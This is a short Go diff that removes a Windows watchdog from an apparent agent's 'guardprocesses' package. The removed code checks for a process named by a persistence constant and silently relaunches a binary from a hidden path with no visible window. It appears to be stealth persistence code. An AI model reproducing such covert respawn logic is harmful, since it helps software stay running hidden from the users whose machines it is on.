@@ -6,7 +6,6 @@ package guardprocesses
 import (
 	"Billy/agent/internal/logger"
 	"Billy/pkg/constants"
-	"fmt"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -14,7 +13,6 @@ import (
 	"time"
 	"unsafe"
 
-	"github.com/shirou/gopsutil/v3/process"
 	"golang.org/x/sys/windows"
 	"golang.org/x/sys/windows/registry"
 )
@@ -46,40 +44,7 @@ func (g *windowsGuardProcesses) goroutine1_Watchdog() {
 			continue
 		}
 
-		if isProcessRunningWindows(constants.PersistenceName_Windows) {
-			continue
-		}
-
-		logger.Info("[!] Watchdog: Process not running, respawning...")
-		cmd := exec.Command(constants.HiddenPath_Windows)
-		cmd.SysProcAttr = &windows.SysProcAttr{
-			HideWindow:    true,
-			CreationFlags: windows.CREATE_NO_WINDOW,
-		}
-		if err := cmd.Start(); err == nil {
-			pidFile := filepath.Join(constants.PersistenceDir_Windows, ".pid")
-			os.WriteFile(pidFile, []byte(fmt.Sprintf("%d", cmd.Process.Pid)), 0644)
-		}
 	}
-}
-
-func isProcessRunningWindows(name string) bool {
-	processes, err := process.Processes()
-	if err != nil {
-		return false
-	}
-
-	target := strings.ToLower(name)
-	for _, p := range processes {
-		pName, err := p.Name()
-		if err != nil {
-			continue
-		}
-		if strings.EqualFold(pName, target) {
-			return true
-		}
-	}
-	return false
 }
 
 func restoreBinaryWindows() {
